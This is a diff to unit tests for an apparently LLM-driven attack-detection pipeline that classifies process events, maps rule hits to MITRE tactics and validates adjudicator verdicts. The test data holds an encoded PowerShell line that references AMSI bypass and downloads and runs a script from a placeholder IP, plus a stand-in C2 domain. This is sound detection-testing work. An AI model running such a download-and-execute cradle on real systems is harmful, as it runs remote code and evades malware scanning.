@@ -5,7 +5,7 @@ import unittest
 from pathlib import Path
 
 from submission_agent.config import DEFAULT_ANALYZER, PipelineConfig, RuntimeEnv
-from submission_agent.context.assembler import render_evidence_bundle_with_groups
+from submission_agent.context.assembler import build_adjudicator_process_tree_bundle
 from submission_agent.context.skills import select_skills_for_scenario
 from submission_agent.detectors.ta_semantics import build_semantic_ta_pool
 from submission_agent.detectors.universal_rules import evaluate_universal_rules
@@ -40,9 +40,9 @@ def _b64_utf16le(script: str) -> str:
 
 class TestV13Features(unittest.TestCase):
     def test_v13_version_contract(self) -> None:
-        self.assertEqual(DEFAULT_ANALYZER, "aptagent_v17")
+        self.assertEqual(DEFAULT_ANALYZER, "aptagent_v19")
         cfg = PipelineConfig.load()
-        self.assertEqual(cfg.analyzer, "aptagent_v17")
+        self.assertEqual(cfg.analyzer, "aptagent_v19")
 
     def test_v13_core_witness_recall_and_container_isolation(self) -> None:
         graph = ScenarioEntityGraph("v13-witness")
@@ -210,10 +210,11 @@ class TestV13Features(unittest.TestCase):
         graph.ext_dom_total_hits["c2.evil-example.net"] = 1
 
         core, ambient = classify_process_events(graph, node, is_container=False)
-        for pid in ("c1", "m_ntdll", "m_mscoreei", "m_ecar_kb", "f_bat", "rt_svc", "d_rare", "fl_445", "fl_135", "fl_eph"):
+        for pid in ("c1", "f_bat", "rt_svc", "d_rare", "fl_445", "fl_135", "fl_eph"):
             self.assertIn(pid, core)
-        self.assertIn("f_cache", ambient)
-        self.assertNotIn("f_cache", core)
+        for pid in ("m_ntdll", "m_mscoreei", "m_ecar_kb", "f_cache"):
+            self.assertIn(pid, ambient)
+            self.assertNotIn(pid, core)
 
         core_cont, amb_cont = classify_process_events(graph, node, is_container=True)
         self.assertIn("fl_135", core_cont)
@@ -287,7 +288,7 @@ class TestV13Features(unittest.TestCase):
         )
         hits_exec = evaluate_universal_rules(ev_exec)
         self.assertTrue(
-            any(h.rule_id == "EXEC_PS_ENCODED" and h.tactics == ("TA0002", "TA0005") for h in hits_exec)
+            any(h.rule_id == "EXEC_PS_ENCODED" and h.tactics == ("TA0002",) for h in hits_exec)
         )
 
         enc_amsi = _b64_utf16le("[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils'); IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.9/b.ps1')")
@@ -308,7 +309,9 @@ class TestV13Features(unittest.TestCase):
 
         sem_obf = build_semantic_ta_pool(["ps1"], events_by_id={"ps1": ev_exec}, rule_hits_by_id={"ps1": hits_exec})
         self.assertIn("TA0002", sem_obf)
-        self.assertIn("TA0005", sem_obf)
+        self.assertNotIn("TA0005", sem_obf)
+        sem_amsi = build_semantic_ta_pool(["ps2"], events_by_id={"ps2": ev_amsi}, rule_hits_by_id={"ps2": hits_amsi})
+        self.assertIn("TA0005", sem_amsi)
 
         enc_ops = _b64_utf16le("&chcp.com 65001 > $null\n$exec_wrapper_str = [System.Console]::In.ReadToEnd()")
         ev_ops = NormalizedEvent(
@@ -457,18 +460,20 @@ class TestV13Features(unittest.TestCase):
 
         basket = EvidenceBasket(graph)
         basket.register_visible_clusters(["C001", "C002"], is_initial=True)
-        bundle_txt, group_map = render_evidence_bundle_with_groups(
+        msgs_pt, proc_map, locked_p, _ = build_adjudicator_process_tree_bundle(
             graph=graph,
             basket=basket,
             confirmed_clusters=[c1, c2],
             extra_pids=[],
             excluded_pids=set(),
+            attack_summary="implant chain",
             pid_to_clusters={},
-            include_groups=True,
         )
-        self.assertIn("EVENT GROUPS", bundle_txt)
-        self.assertIn("network_sensor", bundle_txt)
-        self.assertEqual(set(group_map["G1"]), set(noise_pids))
+        bundle_txt = msgs_pt[1]["content"]
+        self.assertIn("[LOCKED_ANCHOR]", bundle_txt)
+        self.assertIn("sensor-net", bundle_txt)
+        self.assertIn("P1", locked_p)
+        self.assertIn("p_main", proc_map["P1"])
 
         val = validate_role_output(
             "adjudicator",
@@ -476,12 +481,12 @@ class TestV13Features(unittest.TestCase):
                 "action": "verdict",
                 "verdict": "attack",
                 "confirmed_clusters": ["C001"],
-                "exclude_group_ids": ["g1"],
+                "exclude_processes": ["p02"],
             },
             valid_clusters={"C001", "C002"},
         )
         self.assertTrue(val.ok)
-        self.assertEqual(val.normalized["exclude_group_ids"], ["G1"])
+        self.assertEqual(val.normalized["exclude_processes"], ["P2"])
 
         class _StubRouter(ModelRouter):
             def __init__(self, cfg: PipelineConfig) -> None:
@@ -490,11 +495,12 @@ class TestV13Features(unittest.TestCase):
                 super().__init__(client=client, config=cfg, available_models=["deepseek-v4.1-flash", "glm-5.3"])
                 self._vote_calls = 0
 
-            def call_structured(self, **_kwargs):
+            def call_structured(self, **kwargs):
                 with self._lock:
                     self._vote_calls += 1
                     vote_idx = self._vote_calls
                 clusters = ["C001", "C002"] if vote_idx == 1 else ["C001"]
+                used_mdl = str(kwargs.get("model") or ("deepseek-v4.1-flash" if vote_idx == 1 else "glm-5.3"))
                 return StructuredCallResult(
                     ok=True,
                     data={
@@ -502,10 +508,9 @@ class TestV13Features(unittest.TestCase):
                         "verdict": "attack",
                         "confirmed_clusters": clusters,
                         "exclude_event_aliases": [basket.register_event("p_login")],
-                        "exclude_group_ids": ["G1"],
                     },
                     response=None,
-                    model="deepseek-v4.1-flash",
+                    model=used_mdl,
                     effort="low",
                     cost_cny=0.01,
                 )
